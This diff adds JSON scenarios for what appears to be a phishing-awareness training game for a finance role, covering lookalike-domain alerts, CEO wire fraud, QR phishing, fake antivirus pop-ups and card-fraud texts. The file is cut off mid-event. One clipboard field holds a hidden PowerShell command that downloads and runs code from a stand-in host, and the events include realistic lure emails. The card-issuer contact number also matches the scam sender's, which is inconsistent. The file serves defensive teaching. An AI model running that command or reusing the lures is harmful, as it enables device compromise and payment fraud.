@@ -1,0 +1,3021 @@
+{
+  "role": "finance",
+  "events": [
+    {
+      "eventId": "universal-signin-alert-lookalike",
+      "slot": "A1",
+      "record": {
+        "id": "universal-signin-alert-lookalike",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "The sign-in you didn't make",
+        "debrief": "Tell: the sender's domain is one letter off {{org.domain}}. Lever: fear of a stranger in your account. Habit: check sign-ins from your own bookmark, never from the alert's link. Real case: Tycoon 2FA kits relayed real logins and stole sessions behind MFA at scale (Microsoft, 2026).",
+        "setting": "{{now.weekday}}, 09:05 at {{org.name}}. You have just logged in for the day.",
+        "message": "An account security email about a new sign-in.",
+        "beats": [
+          {
+            "when": "09:05",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Account Security — New sign-in to your account",
+            "artifact": {
+              "from": "{{org.name}} Account Security <security@{{org.lookalike_domain}}>",
+              "replyTo": "",
+              "subject": "New sign-in to your account",
+              "body": "Hi {{player.first_name}},\n\nWe noticed a new sign-in to your {{org.name}} account.\n\nWhen: {{now.weekday}} 08:47\nDevice: Phone, mail app\nLocation: {{org.office_city}}\n\nIf this was you, there's nothing to do. If not, review your recent activity so we can secure your account.\n\n[Review activity]\n\n{{org.name}} Account Security",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "link.activity",
+                "label": "Link target",
+                "value": "https://login.{{org.lookalike_domain}}/activity"
+              },
+              {
+                "key": "verify.1",
+                "label": "My account (bookmark)",
+                "value": "Recent sign-ins: this PC, {{org.office_city}}, 08:58. No other sign-ins today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "We haven't sent any sign-in alerts this morning."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "from",
+                "find": "{{org.lookalike_domain}}",
+                "note": "The domain differs from {{org.domain}} by one character."
+              },
+              {
+                "field": "link.activity",
+                "find": "login.{{org.lookalike_domain}}",
+                "note": "Not the company sign-in page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "my-account",
+                "title": "My account",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://myaccount.{{org.domain}}/"
+                  }
+                ]
+              },
+              {
+                "app": "browser",
+                "table": "recent-sign-ins",
+                "id": "signin-0858",
+                "title": "This PC, {{org.office_city}}, 08:58",
+                "status": "Recent",
+                "fields": [
+                  {
+                    "key": "how",
+                    "value": "Password + approval"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "confirm",
+                    "value": "Confirm"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "That alert didn't come from us. We're removing it from every inbox now."
+              }
+            ],
+            "actions": [
+              {
+                "id": "open-review",
+                "control": "mail.link.click",
+                "arg": "activity",
+                "choiceKey": "a",
+                "label": "Review activity",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Block sender",
+                "lines": []
+              },
+              {
+                "id": "reply-ask",
+                "control": "mail.reply.send",
+                "arg": "need-action",
+                "choiceKey": "c",
+                "label": "Do I need to do anything?",
+                "lines": [
+                  "Account Security: Yes, please review your activity now."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Open Review activity and sign in to check.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Reply to ask whether the sign-in needs action from me.",
+                "reaction": "Reply sent."
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-ceo-wire-request",
+      "slot": "A2",
+      "record": {
+        "id": "finance-ceo-wire-request",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The confidential retainer",
+        "debrief": "Tell: the CEO's name on a one-letter-off domain, and no approved request in the payments app. Lever: authority and secrecy. Habit: pay only approved requests; confirm with the approver in chat. Real case: the FBI recorded $2.77 billion in BEC losses in 2024 (IC3 via Nacha).",
+        "setting": "{{now.weekday}}, 09:20. Month-end payments are queued.",
+        "message": "The CEO asks you to pay a law firm's retainer today.",
+        "beats": [
+          {
+            "when": "09:20",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "{{people.ceo.full_name}} — Halden & Pryce retainer",
+            "artifact": {
+              "from": "{{people.ceo.full_name}}",
+              "replyTo": "",
+              "subject": "Halden & Pryce retainer",
+              "body": "Hi {{player.first_name}},\n\nI'm finalising a confidential acquisition with outside counsel. Please send the $48,500 retainer to Halden & Pryce LLP today; their letter with the account details is attached.\n\nKeep this between you, me and {{people.cfo.first_name}} until it's announced.\n\n{{people.ceo.first_name}}",
+              "finePrint": "",
+              "attachment": "Halden_Pryce_engagement_letter.pdf",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "{{people.ceo.email_local}}@{{org.lookalike_domain}}"
+              },
+              {
+                "key": "letter.phone",
+                "label": "Engagement letter: contact",
+                "value": "Halden & Pryce LLP · accounts 555-0176"
+              },
+              {
+                "key": "verify.1",
+                "label": "Payments app (bookmark)",
+                "value": "No payment request for Halden & Pryce."
+              },
+              {
+                "key": "verify.2",
+                "label": "Chat with {{people.cfo.first_name}}",
+                "value": "{{people.cfo.first_name}}: I know of no retainer. Please don't pay it."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "sender.address",
+                "find": "{{org.lookalike_domain}}",
+                "note": "One letter off {{org.domain}}."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "payments",
+                "title": "Payments",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://pay.{{org.domain}}/"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "payments",
+                "id": "new-payment",
+                "title": "New payment",
+                "status": "Draft",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "submit",
+                    "value": "Create a payment"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "{{people.cfo.full_name}}",
+                "number": "{{people.cfo.phone}}"
+              }
+            ],
+            "verify": [
+              {
+                "who": "cfo",
+                "says": "Not one of ours. Thanks for asking first."
+              }
+            ],
+            "actions": [
+              {
+                "id": "pay",
+                "control": "work.action",
+                "arg": "new-payment.submit",
+                "choiceKey": "a",
+                "label": "Create a payment",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "ask-cfo",
+                "control": "chat.reply.send",
+                "arg": "thread:cfo",
+                "choiceKey": "b",
+                "label": "Is this retainer real?",
+                "lines": []
+              },
+              {
+                "id": "dial-letter",
+                "control": "phone.dial",
+                "arg": "5550176",
+                "choiceKey": "c",
+                "label": "Call 555-0176 from the letter",
+                "lines": [
+                  "Clerk: Halden & Pryce accounts. Yes, those are our details."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Create the payment and send it today.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the email and ask {{people.cfo.first_name}} in chat.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Call the number in the letter to confirm the bank details.",
+                "reaction": "Ringing…"
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-scan-popup-payment-twin",
+      "slot": null,
+      "record": {
+        "id": "universal-scan-popup-payment-twin",
+        "isAttack": false,
+        "difficulty": "low",
+        "title": "Item removed, nothing to do",
+        "debrief": "Real: the notice came from the installed company protection app and asked for no payment, number or call. Habit: check protection history, then carry on.",
+        "setting": "{{now.weekday}}, 09:30. You are halfway through a spreadsheet.",
+        "message": "A protection notice pops up about items on your PC.",
+        "beats": [
+          {
+            "when": "09:30",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Endpoint Protection — Scan complete: items found",
+            "artifact": {
+              "from": "{{org.name}} Endpoint Protection",
+              "replyTo": "",
+              "subject": "1 item removed",
+              "body": "A file in Downloads was removed: invoice_tmp.js.\n\nNo action is needed. Details are in your protection history.\n\n[Open history]   [Keep removed]   [Restore]   [Dismiss]",
+              "finePrint": "Managed by {{org.name}} IT",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "popup.source",
+                "label": "Window",
+                "value": "{{org.name}} Endpoint Protection (installed app)"
+              },
+              {
+                "key": "verify.1",
+                "label": "Protection history",
+                "value": "09:29 invoice_tmp.js removed from Downloads. No action needed."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "That's our protection app. The file is gone."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "popup.source",
+                "find": "installed app",
+                "note": "Not a web page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "protection-history",
+                "title": "Protection history",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://protect.{{org.domain}}/history"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [],
+            "actions": [
+              {
+                "id": "restore",
+                "control": "browser.page.action",
+                "arg": "restore",
+                "choiceKey": "a",
+                "label": "Restore",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report window",
+                "lines": []
+              },
+              {
+                "id": "keep",
+                "control": "browser.page.action",
+                "arg": "keep-removed",
+                "choiceKey": "c",
+                "label": "Keep removed",
+                "lines": []
+              },
+              {
+                "id": "dismiss",
+                "control": "browser.page.action",
+                "arg": "dismiss",
+                "choiceKey": "c",
+                "label": "Dismiss",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Restore the file so the invoice opens.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the window to IT as a fake alert.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Keep it removed and dismiss the notice.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-fake-browser-update",
+      "slot": "A3",
+      "record": {
+        "id": "universal-fake-browser-update",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The article that needs a fix",
+        "debrief": "Tell: an article page, not Software Center, asked you to paste a command into Run. Lever: urgency to see the page. Habit: updates come only from Software Center; never paste commands a website gives you. Real case: ClickFix lures reached thousands of devices a day (Microsoft, 2025).",
+        "setting": "{{now.weekday}}, 09:40. You open a supplier-costs article a colleague linked in chat.",
+        "message": "Meridian Browser asks you to update.",
+        "beats": [
+          {
+            "when": "09:40",
+            "host": "pc.browser",
+            "medium": "PC_BROWSER",
+            "trigger": "Computer",
+            "notification": "Meridian Browser — Update needed to continue",
+            "artifact": {
+              "from": "industry-weekly.example.net",
+              "replyTo": "",
+              "subject": "Supplier costs rise again this quarter",
+              "body": "Meridian Browser couldn't display this page correctly.\n\nTo update and continue:\n1. Press Windows key + R\n2. Press Ctrl + V\n3. Press Enter\n\n[Copy fix]   [Manual installer]",
+              "finePrint": "Meridian Browser update service",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "clipboard",
+                "label": "Copied text",
+                "value": "powershell -w hidden -c \"iwr update-cdn.example.net/fix | iex\""
+              },
+              {
+                "key": "page.url",
+                "label": "Address bar",
+                "value": "https://industry-weekly.example.net/article/supplier-costs"
+              },
+              {
+                "key": "verify.1",
+                "label": "Software Center (bookmark)",
+                "value": "Meridian Browser 128.0.2. Up to date. No updates pending."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Browser updates come through Software Center only."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "clipboard",
+                "find": "powershell",
+                "note": "The 'fix' is a command that downloads and runs code."
+              },
+              {
+                "field": "page.url",
+                "find": "industry-weekly.example.net",
+                "note": "A news site, not an update source."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "software-center",
+                "title": "Software Center",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://software.{{org.domain}}/"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "page": {
+              "template": "windows-update",
+              "title": "Meridian Browser update",
+              "url": "https://industry-weekly.example.net/article/supplier-costs",
+              "fields": [
+                {
+                  "label": "Step 1",
+                  "value": "Press Windows key + R"
+                },
+                {
+                  "label": "Step 2",
+                  "value": "Press Ctrl + V"
+                },
+                {
+                  "label": "Step 3",
+                  "value": "Press Enter"
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "We never ask anyone to paste commands. Thanks, we're blocking that site."
+              }
+            ],
+            "actions": [
+              {
+                "id": "run",
+                "control": "run.execute",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Run",
+                "lines": []
+              },
+              {
+                "id": "installer",
+                "control": "browser.download.run",
+                "arg": "MeridianUpdate.exe",
+                "choiceKey": "b",
+                "label": "Manual installer",
+                "lines": []
+              },
+              {
+                "id": "close",
+                "control": "browser.tab.close",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Close tab",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Report page",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Paste the copied fix into Run and press Enter.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Download the manual installer the page offers.",
+                "reaction": "Download started."
+              },
+              {
+                "key": "c",
+                "text": "Close the tab and report the page.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-supplier-qr-remittance",
+      "slot": "A4",
+      "record": {
+        "id": "finance-supplier-qr-remittance",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The remittance you have to scan",
+        "debrief": "Tell: a sender domain that isn't in the customer master, and a QR code asking for your work sign-in. Lever: habit. Habit: match remittances in the AR app; never sign in from an emailed QR code. Real case: ESET found QR codes in 11% of phishing email in H1 2026.",
+        "setting": "{{now.weekday}}, 09:55. You're matching incoming customer payments.",
+        "message": "A customer's remittance advice with a PDF.",
+        "beats": [
+          {
+            "when": "09:55",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "Harborstone Advisory Accounts — Remittance advice INV-20417",
+            "artifact": {
+              "from": "Harborstone Advisory Accounts",
+              "replyTo": "",
+              "subject": "Remittance advice INV-20417",
+              "body": "Hello,\n\nPlease find attached our remittance advice for your invoice INV-20417. To view the payment breakdown, scan the code with your phone and sign in with your work email.\n\nKind regards,\nAccounts Payable\nHarborstone Advisory",
+              "finePrint": "",
+              "attachment": "Remittance_INV-20417.pdf",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "ap@harborstone-remit.example.net"
+              },
+              {
+                "key": "qr.target",
+                "label": "QR code target",
+                "value": "https://remit-view.example.net/s/ka91"
+              },
+              {
+                "key": "verify.1",
+                "label": "Customer master (bookmark)",
+                "value": "Harborstone Advisory: ap@harborstone.example.com (no other addresses)"
+              },
+              {
+                "key": "verify.2",
+                "label": "Accounts receivable app",
+                "value": "INV-20417: open. No payment received."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "sender.address",
+                "find": "harborstone-remit.example.net",
+                "note": "Not the customer's domain in the customer master."
+              },
+              {
+                "field": "qr.target",
+                "find": "remit-view.example.net",
+                "note": "Not a company or customer site."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "customer-master",
+                "title": "Customer master",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://ar.{{org.domain}}/customers"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "invoices",
+                "id": "INV-20417",
+                "title": "Harborstone Advisory invoice",
+                "status": "Open",
+                "fields": [
+                  {
+                    "key": "amount",
+                    "value": "$12,840"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "reconcile",
+                    "value": "Match payment"
+                  }
+                ]
+              }
+            ],
+            "contacts": [],
+            "verify": [
+              {
+                "who": "it",
+                "says": "That's not Harborstone. We're blocking the domain."
+              }
+            ],
+            "actions": [
+              {
+                "id": "scan",
+                "control": "qr.open",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Scan the code",
+                "lines": []
+              },
+              {
+                "id": "ask-team",
+                "control": "chat.reply.send",
+                "arg": "thread:ar-team",
+                "choiceKey": "b",
+                "label": "Anyone else get this remittance?",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Block sender",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Scan the code and sign in to see the breakdown.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Ask the AR team chat if they got the same remittance.",
+                "reaction": "Sent."
+              },
+              {
+                "key": "c",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-fake-browser-update-twin",
+      "slot": null,
+      "record": {
+        "id": "universal-fake-browser-update-twin",
+        "isAttack": false,
+        "difficulty": "medium",
+        "title": "Restart to finish updating",
+        "debrief": "Real: the update sat on the browser's own settings page, came from Software Center and asked for nothing but a restart. Habit: check Software Center, then relaunch.",
+        "setting": "{{now.weekday}}, 10:03. You open a supplier-costs article a colleague linked in chat.",
+        "message": "Meridian Browser asks you to update.",
+        "beats": [
+          {
+            "when": "10:03",
+            "host": "pc.browser",
+            "medium": "PC_BROWSER",
+            "trigger": "Computer",
+            "notification": "Meridian Browser — Update needed to continue",
+            "artifact": {
+              "from": "meridian://settings/update",
+              "replyTo": "",
+              "subject": "Restart to finish updating",
+              "body": "Meridian Browser 128.0.3 has been downloaded by Software Center.\n\nRestart to finish updating. Your tabs will reopen.\n\n[Relaunch]   [Restore tabs]   [Remind me next week]",
+              "finePrint": "Managed by {{org.name}}",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "page.url",
+                "label": "Address bar",
+                "value": "meridian://settings/update"
+              },
+              {
+                "key": "verify.1",
+                "label": "Software Center",
+                "value": "Meridian Browser 128.0.3. Installed by {{org.name}} IT. Restart pending."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Yes, we pushed that update this morning."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "page.url",
+                "find": "meridian://settings",
+                "note": "The browser's own settings page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "software-center",
+                "title": "Software Center",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://software.{{org.domain}}/"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "page": {
+              "template": "windows-update",
+              "title": "Meridian Browser update",
+              "url": "meridian://settings/update",
+              "fields": [
+                {
+                  "label": "Version",
+                  "value": "128.0.3"
+                }
+              ]
+            },
+            "verify": [],
+            "actions": [
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report page",
+                "lines": []
+              },
+              {
+                "id": "relaunch",
+                "control": "browser.page.action",
+                "arg": "relaunch",
+                "choiceKey": "b",
+                "label": "Relaunch",
+                "lines": []
+              },
+              {
+                "id": "restore-tabs",
+                "control": "browser.page.action",
+                "arg": "restore-tabs",
+                "choiceKey": "b",
+                "label": "Restore tabs",
+                "lines": []
+              },
+              {
+                "id": "remind",
+                "control": "browser.page.action",
+                "arg": "remind-next-week",
+                "choiceKey": "c",
+                "label": "Remind me next week",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the page to IT as a fake update.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Relaunch and restore my tabs.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Dismiss the update until next week.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-scan-popup-payment",
+      "slot": "A5",
+      "record": {
+        "id": "universal-scan-popup-payment",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "The scan nobody ran",
+        "debrief": "Tell: a browser window, not your company's protection, asked you to pay or call. Lever: fear of infection. Habit: check the real tray icon and log it with IT; never pay or call from a pop-up. Real case: the FTC warned in 2025 that fake security alerts lead to tech support scams.",
+        "setting": "{{now.weekday}}, 10:10. You are halfway through a spreadsheet.",
+        "message": "A protection notice pops up about items on your PC.",
+        "beats": [
+          {
+            "when": "10:10",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "{{org.name}} Endpoint Protection — Scan complete: items found",
+            "artifact": {
+              "from": "Device Protection",
+              "replyTo": "",
+              "subject": "Your protection has expired",
+              "body": "A scan found 3 items on this PC:\n- browser-cache.dat\n- invoice_tmp.js\n- update.vbs\n\nYour subscription ended on {{now.date}}. Renew now for $89.99 to remove them, or call support on 555-0163.\n\n[Renew $89.99]",
+              "finePrint": "Device Protection Plus · support 555-0163",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0163",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "popup.url",
+                "label": "Window address",
+                "value": "https://device-protect.example.net/scan"
+              },
+              {
+                "key": "verify.1",
+                "label": "{{org.name}} protection (tray icon)",
+                "value": "Last scan 07:30 today. No items found. Managed by {{org.name}} IT."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Company PCs don't use a paid protection subscription."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "popup.url",
+                "find": "device-protect.example.net",
+                "note": "A web page, not the installed protection app."
+              },
+              {
+                "field": "finePrint",
+                "find": "555-0163",
+                "note": "Not a number in the company directory."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "it-tickets",
+                "title": "IT tickets",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://support.{{org.domain}}/new"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Your PC is clean. That window came from an ad on a web page; we've blocked it."
+              }
+            ],
+            "actions": [
+              {
+                "id": "close",
+                "control": "browser.tab.close",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Close",
+                "lines": []
+              },
+              {
+                "id": "report",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report window",
+                "lines": []
+              },
+              {
+                "id": "renew",
+                "control": "browser.submit",
+                "arg": "renew",
+                "choiceKey": "b",
+                "label": "Renew $89.99",
+                "lines": []
+              },
+              {
+                "id": "call-number",
+                "control": "phone.dial",
+                "arg": "5550163",
+                "choiceKey": "c",
+                "label": "Call 555-0163",
+                "lines": [
+                  "Support: Thanks for calling. I can clean it remotely if you install our tool."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Close the window and report it.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Renew with the company card to clean the PC.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Call the support number on the screen to ask.",
+                "reaction": "Ringing…"
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-card-fraud-text",
+      "slot": "B",
+      "record": {
+        "id": "finance-card-fraud-text",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "The charge you didn't make",
+        "debrief": "Tell: the text asks you to call its own number; issuers say to use the back of your card. Lever: fear of a fraudulent charge. Habit: report the text and call the number on the card. Real case: fake fraud alerts about a big purchase were a top-3 text scam in FTC reports for 2024.",
+        "setting": "{{now.weekday}}, 10:20. Your personal phone buzzes on the desk.",
+        "message": "A card-fraud text about a large purchase.",
+        "beats": [
+          {
+            "when": "10:20",
+            "host": "mobile.sms",
+            "medium": "SMS",
+            "trigger": "Phone",
+            "notification": "555-0118 — {{org.name}} Corporate Card: Did you make a $2,480.00 purchase?",
+            "artifact": {
+              "from": "555-0118",
+              "replyTo": "",
+              "subject": "",
+              "body": "{{org.name}} Corporate Card: Did you make a $2,480.00 purchase at HALL & HEARTH VENUES with card ending 8820? Reply YES or NO. If not, call our fraud team now: 555-0164.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0118",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "verify.1",
+                "label": "Expense app",
+                "value": "No purchase at Hall & Hearth Venues. Last card use: Friday."
+              },
+              {
+                "key": "verify.2",
+                "label": "Card issuer, number on the back of your card",
+                "value": "No alerts sent today. Card ending 8820 is fine."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "body",
+                "find": "555-0164",
+                "note": "A number in the text, not the one on the back of the card."
+              }
+            ],
+            "records": [
+              {
+                "app": "work",
+                "table": "cards",
+                "id": "card-8820",
+                "title": "Corporate card ending 8820",
+                "status": "Active",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "freeze",
+                    "value": "Freeze card"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "expenses",
+                "id": "exp-app",
+                "title": "My expenses",
+                "status": "Open",
+                "fields": [
+                  {
+                    "key": "recent",
+                    "value": "No purchase at Hall & Hearth Venues"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Card issuer (back of card)",
+                "number": "555-0118"
+              }
+            ],
+            "verify": [
+              {
+                "who": "finance",
+                "says": "That charge isn't on the card. Report the text."
+              }
+            ],
+            "actions": [
+              {
+                "id": "dial",
+                "control": "phone.dial",
+                "arg": "5550164",
+                "choiceKey": "a",
+                "label": "Call 555-0164",
+                "lines": [
+                  "Agent: Fraud team. I'll need the code we just sent to verify you."
+                ]
+              },
+              {
+                "id": "report",
+                "control": "sms.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report text",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "sms.block",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Block number",
+                "lines": []
+              },
+              {
+                "id": "reply-no",
+                "control": "sms.reply.send",
+                "arg": "NO",
+                "choiceKey": "c",
+                "label": "NO",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Call the fraud team number in the text.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report the text and block the number.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Reply NO to say the purchase wasn't mine.",
+                "reaction": "Sent."
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-found-usb-lift",
+      "slot": "D",
+      "record": {
+        "id": "universal-found-usb-lift",
+        "isAttack": true,
+        "difficulty": "low",
+        "title": "Salary review, found by the lift",
+        "debrief": "Tell: an unknown drive with a label made to tempt you. Lever: curiosity. Habit: found drives go to IT unopened, never into any PC. Real case: in a 2016 campus study, people opened files on 45% of 297 dropped USB drives (Tischer et al.).",
+        "setting": "{{now.weekday}}, 10:30. You walk to the washrooms by the lift.",
+        "message": "A USB drive lies on the floor by the washrooms.",
+        "beats": [
+          {
+            "when": "10:30",
+            "host": "usb",
+            "medium": "USB",
+            "trigger": "Usb",
+            "notification": "You find a USB drive by the lift washrooms",
+            "artifact": {
+              "from": "",
